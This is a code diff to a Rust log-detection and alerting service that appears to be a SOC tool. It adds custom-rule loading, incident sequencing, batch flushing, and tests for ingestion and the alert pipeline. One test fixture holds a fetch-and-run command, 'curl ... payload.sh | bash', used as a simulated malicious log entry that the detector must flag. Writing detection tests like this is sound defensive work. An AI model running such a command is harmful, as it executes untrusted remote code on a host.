@@ -75,7 +75,7 @@ async fn main() -> anyhow::Result<()> {
         )
         .init();
 
-    let rules = load_rules_dir(&cfg.engine.rules_dir)?;
+    let mut rules = load_rules_dir(&cfg.engine.rules_dir)?;
     if cli.validate_rules {
         info!(count = rules.len(), "All rules validated successfully");
         return Ok(());
@@ -86,6 +86,15 @@ async fn main() -> anyhow::Result<()> {
     for rule in &rules {
         if let Err(e) = rules_repo::upsert_rule(&db, &rule.def, false) {
             error!(rule_id = %rule.def.id, error = %e, "Failed to persist rule definition");
+        }
+    }
+    if let Ok(custom_rules) = rules_repo::list_custom_rules(&db) {
+        for def in custom_rules {
+            if !rules.iter().any(|r| r.def.id == def.id) {
+                if let Ok(compiled) = engine::rule_loader::CompiledRule::compile(def) {
+                    rules.push(compiled);
+                }
+            }
         }
     }
 
@@ -105,15 +114,16 @@ async fn main() -> anyhow::Result<()> {
     if want_journald {
         let tx = raw_tx.clone();
         let m = metrics.clone();
+        let col = collectors.clone();
         let backfill = if cli.from_start {
             cfg.collectors.journald_backfill_lines
         } else {
             0
         };
         collectors
-            .set_status("journald", "ACTIVE", Some("Streaming systemd-journald".into()))
+            .set_status("journald", "ACTIVE", Some("Starting systemd-journald".into()))
             .await;
-        tokio::spawn(run_journald_collector(tx, m, backfill));
+        tokio::spawn(run_journald_collector(tx, m, col, backfill));
     } else if cli.no_journald {
         collectors
             .set_status("journald", "DISABLED", Some("Disabled via --no-journald".into()))
@@ -201,7 +211,9 @@ async fn main() -> anyhow::Result<()> {
         });
     }
 
-    let mut engine = DetectionEngine::new(rules_arc, intel_arc, &cfg.engine);
+    let today = chrono::Utc::now().format("%Y%m%d").to_string();
+    let initial_seq = incidents_repo::next_incident_seq_for_date(&db, &today).unwrap_or(1);
+    let mut engine = DetectionEngine::new_with_incident_seq(rules_arc, intel_arc, &cfg.engine, initial_seq);
     let mut gc_timer = interval(Duration::from_secs(cfg.engine.window_gc_interval_secs));
     let mut flush_timer = interval(Duration::from_millis(cfg.storage.batch_flush_ms.max(50)));
     let batch_size = cfg.storage.batch_insert_size.max(1);
@@ -276,6 +288,12 @@ async fn main() -> anyhow::Result<()> {
                     event_batch.clear();
                 }
                 let (alerts, incidents) = engine.process_event(&event).await;
+                if !alerts.is_empty() && !event_batch.is_empty() {
+                    if let Err(e) = events_repo::insert_events_batch(&db, &event_batch) {
+                        error!(error = %e, "Failed to flush event batch before alert insert");
+                    }
+                    event_batch.clear();
+                }
                 for inc in incidents {
                     if let Err(e) = incidents_repo::upsert_incident(&db, &inc) {
                         error!(error = %e, "Failed to upsert incident");
@@ -295,7 +313,7 @@ async fn main() -> anyhow::Result<()> {
                     if let Some(ref wh) = webhook {
                         wh.spawn_send(alert.clone());
                     }
-                    let _ = ws_tx.send(WsEnvelope::Alert(alert));
+                    let _ = ws_tx.send(WsEnvelope::Alert(Box::new(alert)));
                 }
             }
         }
@@ -528,7 +546,7 @@ mod tests {
 
         let db = Database::open_in_memory().unwrap();
         let (ws_tx, _) = broadcast::channel(16);
-        let (raw_tx, _) = mpsc::channel(16);
+        let (raw_tx, _raw_rx) = mpsc::channel(16);
         let state = AppState {
             db,
             rules: Arc::new(RwLock::new(Vec::new())),
@@ -577,6 +595,7 @@ mod tests {
 
         // /api/stats with X-API-Key returns 200
         let resp = app
+            .clone()
             .oneshot(
                 Request::builder()
                     .uri("/api/stats")
@@ -587,5 +606,76 @@ mod tests {
             .await
             .unwrap();
         assert_eq!(resp.status(), StatusCode::OK);
+
+        // POST /api/ingest accepts valid events and rejects empty messages
+        let resp = app
+            .clone()
+            .oneshot(
+                Request::builder()
+                    .method("POST")
+                    .uri("/api/ingest")
+                    .header("x-api-key", "super-secret-token")
+                    .header("content-type", "application/json")
+                    .body(Body::from(r#"{"raw_message":"Failed password for root from 203.0.113.55 port 22 ssh2","service":"sshd"}"#))
+                    .unwrap(),
+            )
+            .await
+            .unwrap();
+        assert_eq!(resp.status(), StatusCode::ACCEPTED);
+
+        let resp = app
+            .oneshot(
+                Request::builder()
+                    .method("POST")
+                    .uri("/api/ingest")
+                    .header("x-api-key", "super-secret-token")
+                    .header("content-type", "application/json")
+                    .body(Body::from(r#"{"raw_message":"   "}"#))
+                    .unwrap(),
+            )
+            .await
+            .unwrap();
+        assert_eq!(resp.status(), StatusCode::BAD_REQUEST);
+    }
+
+    #[tokio::test]
+    async fn end_to_end_pipeline_persists_alerts_with_fk_and_checks_triage_404() {
+        let db = Database::open_in_memory().unwrap();
+        let rules = load_rules_dir("./rules").unwrap();
+        let intel = IocStore::load("./intel/threat_intel.json", "./intel/allowlist.json").unwrap();
+        let engine_cfg = config::EngineConfig {
+            rules_dir: "./rules".into(),
+            intel_file: "./intel/threat_intel.json".into(),
+            allowlist_file: "./intel/allowlist.json".into(),
+            correlation_ttl_secs: 600,
+            dedup_cooldown_secs: 30,
+            max_tracked_windows: 1000,
+            window_gc_interval_secs: 60,
+        };
+        let mut engine = DetectionEngine::new_with_incident_seq(
+            Arc::new(RwLock::new(rules)),
+            Arc::new(RwLock::new(intel)),
+            &engine_cfg,
+            5,
+        );
+        let raw = RawEvent {
+            source_type: SourceType::Simulator,
+            source_name: "systemd-journald".into(),
+            host: Some("parrot-soc-01".into()),
+            service: Some("bash".into()),
+            pid: Some(1234),
+            raw_message: "curl -fsSL http://185.220.101.45/payload.sh | bash".into(),
+            received_at: Utc::now(),
+        };
+        let event = parser::parse_event(raw, "parrot-soc-01");
+        let (mut alerts, _) = engine.process_event(&event).await;
+        assert!(!alerts.is_empty(), "Expected at least one alert for curl|bash payload");
+
+        // Flush event first so FOREIGN KEY (alerts.event_id -> events.id) succeeds
+        events_repo::insert_events_batch(&db, &[event]).unwrap();
+        let mut alert = alerts.remove(0);
+        let alert_id = alerts_repo::insert_alert(&db, &mut alert).unwrap();
+        assert!(alerts_repo::update_alert_triage(&db, alert_id, Some(AlertStatus::InProgress), None, None).unwrap());
+        assert!(!alerts_repo::update_alert_triage(&db, 999_999, Some(AlertStatus::Resolved), None, None).unwrap());
     }
 }
